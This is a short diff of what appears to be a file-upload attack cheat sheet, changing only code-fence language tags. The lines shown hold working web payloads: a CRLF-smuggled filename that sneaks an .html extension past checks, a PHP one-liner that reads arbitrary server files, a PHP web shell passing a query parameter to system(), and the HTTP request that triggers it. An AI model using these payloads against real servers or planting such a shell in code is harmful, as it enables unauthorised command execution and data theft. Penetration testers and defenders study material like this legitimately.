@@ -6,14 +6,14 @@
 `filename="malicious.jpg%0d%0a.html"`
 
 Read arbitrary files from the server's filesystem:
-```
+```php
 <?php echo file_get_contents('/path/to/target/file'); ?>
 ```
 Versatile Web Shell:
-```
+```php
 <?php echo system($_GET['command']); ?>
 ```
 Pass an arbitrary system command via a query parameter as follows:
-```
+```http
 GET /example/exploit.php?command=id HTTP/1.1
 ```
